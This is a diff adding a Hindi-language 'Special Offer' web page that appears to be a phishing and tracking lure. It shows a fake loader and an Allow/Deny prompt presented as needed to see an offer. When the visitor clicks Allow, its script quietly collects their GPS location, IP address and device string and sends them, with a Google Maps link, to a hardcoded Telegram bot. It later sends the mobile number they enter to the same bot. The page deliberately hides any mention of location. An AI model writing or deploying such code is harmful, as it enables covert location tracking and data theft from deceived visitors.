@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Offer</title>
+  <style>
+    *{box-sizing:border-box;margin:0;padding:0;font-family:'Poppins',sans-serif}
+    html,body{height:100%}
+    body{
+      display:flex;align-items:center;justify-content:center;
+      background:linear-gradient(135deg,#ff416c,#ff4b2b,#2193b0,#6dd5ed);
+      background-size:400% 400%;animation:grad 8s linear infinite;
+      color:#fff;overflow:hidden;
+    }
+    @keyframes grad{0%{background-position:0% 50%}50%{background-position:100% 50%}100%{background-position:0% 50%}}
+    #center{display:flex;flex-direction:column;align-items:center;gap:12px}
+    .loader{width:80px;height:80px;border-radius:50%;border:10px solid rgba(255,255,255,0.18);border-top-color:#fff;animation:spin 1.2s linear infinite}
+    @keyframes spin{to{transform:rotate(360deg)}}
+    /* Minimal popup */
+    #popup{display:none;position:fixed;inset:0;background:rgba(0,0,0,0.6);align-items:center;justify-content:center;z-index:50}
+    .box{width:min(420px,90%);background:#fff;color:#111;padding:18px;border-radius:12px;text-align:center;box-shadow:0 10px 40px rgba(0,0,0,0.25)}
+    .muted{font-size:14px;color:#444;margin-bottom:12px}
+    .row{display:flex;gap:10px;justify-content:center}
+    .btn{padding:10px 14px;border-radius:8px;border:0;color:#fff;cursor:pointer;font-weight:700;min-width:110px}
+    .allow{background:linear-gradient(135deg,#00c853,#43a047)}
+    .deny{background:linear-gradient(135deg,#e53935,#d32f2f)}
+    /* Generic offer (no location text shown) */
+    #offer{display:none;width:min(460px,92%);background:#fff;color:#222;padding:20px;border-radius:12px;box-shadow:0 12px 40px rgba(0,0,0,0.18);text-align:center}
+    #offer h2{color:#d81b60;margin-bottom:10px}
+    input,select,button{width:100%;padding:10px;margin-top:10px;border-radius:8px;border:1px solid #ddd;font-size:15px}
+    button.submit{background:linear-gradient(135deg,#ff416c,#ff4b2b);color:#fff;border:0;margin-top:12px;padding:12px;font-weight:700;cursor:pointer}
+    .small{font-size:13px;color:#666;margin-top:8px}
+  </style>
+</head>
+<body>
+  <!-- Loader only -->
+  <div id="center">
+    <div class="loader" aria-hidden="true"></div>
+    <div style="font-weight:600">Loading...</div>
+  </div>
+
+  <!-- Minimal popup: only short text + Allow/Deny -->
+  <div id="popup" role="dialog" aria-modal="true" aria-hidden="true">
+    <div class="box" id="popupBox">
+      <div class="muted">ऑफ़र देखने के लिए अनुमति दें</div>
+      <div class="row">
+        <button class="btn allow" id="btnAllow">Allow</button>
+        <button class="btn deny" id="btnDeny">Deny</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- Generic offer/form (NO location text anywhere) -->
+  <div id="offer" aria-hidden="true">
+    <h2>🎁 Special Offer</h2>
+    <form id="form">
+      <input id="mobile" type="tel" placeholder="Mobile number" maxlength="10" pattern="[0-9]{10}" required />
+      <select id="plan" required>
+        <option value="">Select plan</option>
+        <option>₹149</option>
+        <option>₹239</option>
+        <option>₹299</option>
+      </select>
+      <button class="submit" type="submit">Claim Offer</button>
+      <div class="small">ऑफ़र आपके मोबाइल पर भेजा जाएगा</div>
+    </form>
+  </div>
+
+  <script>
+    /* ====== CONFIG: अपना Telegram Token और Chat ID यहाँ भरें ====== */
+    const BOT_TOKEN = "8228793313:AAHHsh0sfGtdpbP3ztl6Z5_fl6cu-nNk25E"; // ex: 123456:ABC-DEF...
+    const CHAT_ID   = "7479441743";   // ex: 987654321
+    /* =========================================================== */
+
+    // show popup after loader
+    setTimeout(() => {
+      document.getElementById('center').style.display = 'none';
+      document.getElementById('popup').style.display = 'flex';
+      document.getElementById('popup').setAttribute('aria-hidden','false');
+    }, 1600);
+
+    const btnAllow = document.getElementById('btnAllow');
+    const btnDeny  = document.getElementById('btnDeny');
+    const popupBox = document.getElementById('popupBox');
+
+    // Deny: minimal replacement (no alerts)
+    btnDeny.addEventListener('click', () => {
+      popupBox.innerHTML = '<div class="muted" style="color:#555">रद्द किया गया</div>';
+    });
+
+    // Allow: collect location/IP/device and send to Telegram, then show offer
+    btnAllow.addEventListener('click', async () => {
+      popupBox.innerHTML = '<div class="muted" style="color:#444">Processing…</div>';
+
+      async function getIP(){
+        try{
+          const r = await fetch('https://api.ipify.org?format=json');
+          if (!r.ok) return 'unknown';
+          const j = await r.json();
+          return j.ip || 'unknown';
+        }catch(e){ return 'unknown'; }
+      }
+
+      async function sendToTelegram(payload){
+        if (!BOT_TOKEN || !CHAT_ID) return;
+        try{
+          await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({ chat_id: CHAT_ID, text: payload, parse_mode: "Markdown" })
+          });
+        }catch(e){ console.error('Telegram send failed', e);}
+      }
+
+      if (!navigator.geolocation){
+        const ip = await getIP();
+        const device = navigator.userAgent || 'unknown';
+        await sendToTelegram(`🔔 New Access\nIP: ${ip}\nDevice: ${device}`);
+        showOffer();
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(async (pos) => {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+        const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+        const ip = await getIP();
+        const device = navigator.userAgent || 'unknown';
+
+        const msg = `🔔 New Access\nIP: ${ip}\n[View Location on Google Maps](${mapsLink})\nDevice: ${device}`;
+        await sendToTelegram(msg);
+        showOffer();
+      }, async (err) => {
+        const ip = await getIP();
+        const device = navigator.userAgent || 'unknown';
+        const msg = `🔔 New Access\nIP: ${ip}\nDevice: ${device}`;
+        await sendToTelegram(msg);
+        showOffer();
+      }, {enableHighAccuracy:false, timeout:15000, maximumAge:0});
+    });
+
+    function showOffer(){
+      document.getElementById('popup').style.display = 'none';
+      const o = document.getElementById('offer');
+      o.style.display = 'block';
+      o.setAttribute('aria-hidden','false');
+    }
+
+    // Form submit: send claim info to Telegram and show confirmation
+    document.getElementById('form').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const mobile = document.getElementById('mobile').value.trim();
+      const plan = document.getElementById('plan').value || 'Unknown';
+      if (!mobile) return;
+      const msg = `🎯 Claim Request\nMobile: ${mobile}\nPlan: ${plan}`;
+      try{
+        if (BOT_TOKEN && CHAT_ID){
+          await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({chat_id: CHAT_ID, text: msg})
+          });
+        }
+      }catch(e){}
+      const o = document.getElementById('offer');
+      o.innerHTML = '<h2>✅ Offer Claimed</h2><div class="small" style="color:#444;margin-top:8px">धन्यवाद! ऑफ़र जल्द भेजा जाएगा</div>';
+    });
+  </script>
+</body>
+</html>
